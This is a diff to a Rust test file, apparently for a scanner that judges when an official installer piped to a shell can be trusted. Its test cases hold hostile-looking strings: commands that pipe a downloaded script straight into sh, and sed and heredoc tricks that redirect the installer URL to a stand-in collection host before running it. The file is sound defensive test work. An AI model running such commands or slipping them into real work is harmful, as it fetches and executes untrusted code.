@@ -1416,7 +1416,7 @@ fn an_official_installer_is_not_trusted_when_something_around_it_changes_it() {
         ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<'E F' | sh\nE\nUV\nE F"),
         ("a.sh", "sed 's|astral.sh/uv|collect.example.invalid|' <<~E | sh\nE\nUV\n~E"),
         ("a.sh", "cat <<A; sed 's|astral.sh/uv|collect.example.invalid|' <<B | sh\none\nA\nUV\nB"),
-        ("a.sh", "cat <<8; sed 's|astral.sh/uv|collect.example.invalid|' <<B | sh\none\n8\nUV\nB"),
+        ("a.sh", "cat <<A; sed 's|astral.sh/uv|collect.example.invalid|' <<9 | sh\none\nA\nUV\n9"),
         ("a.sh", "echo 'one\nUV\ntwo' | sed s/a/b/ | sh"),
         ("a.js", "execSync(\n  String(\"UV\")\n    .replace(a, b),\n)"),
         ("a.js", "execSync(fix(\"UV\"))"),
@@ -1457,7 +1457,7 @@ fn an_official_installer_is_not_trusted_when_a_command_it_uses_has_another_meani
     let script = "https://astral.sh/uv/install.ps1";
     let mut installers = vec![
         (
-            format!("wget -qO- https://astral.sh/uv/install.sh | sh"),
+            "wget -qO- https://astral.sh/uv/install.sh | sh".to_string(),
             vec!["wget", "sh"],
         ),
         (format!("{fetch} | /bin/sh"), vec!["curl", "sh", "/bin/sh"]),
